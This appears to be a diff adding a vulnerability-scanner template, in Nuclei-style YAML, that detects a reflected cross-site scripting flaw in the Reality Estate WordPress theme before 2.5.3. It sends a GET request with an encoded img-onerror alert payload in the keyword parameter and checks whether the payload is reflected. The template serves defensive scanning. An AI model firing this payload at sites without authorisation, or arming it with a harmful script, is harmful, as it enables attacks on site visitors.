@@ -1,0 +1,28 @@
+id: wp-reality-estate-theme
+info:
+  name: Reality Estate Multipurpose WP-Theme < 2.5.3 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - wpscan
+  - xss
+  - wordpress
+  - wp
+  - wp-theme
+  - reality
+  - estate
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/properties-with-map/?status&keyword=%22%3E%3Cimg%20src=x%20onerror=(alert)(document.domain);//%22'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(content_type, "text/html")
+    - contains_all(body, "reality", "estate", "><img src=x onerror=(alert)(document.domain)")
+    condition: and
+fingerprint:
+  technologies:
+  - wordpress
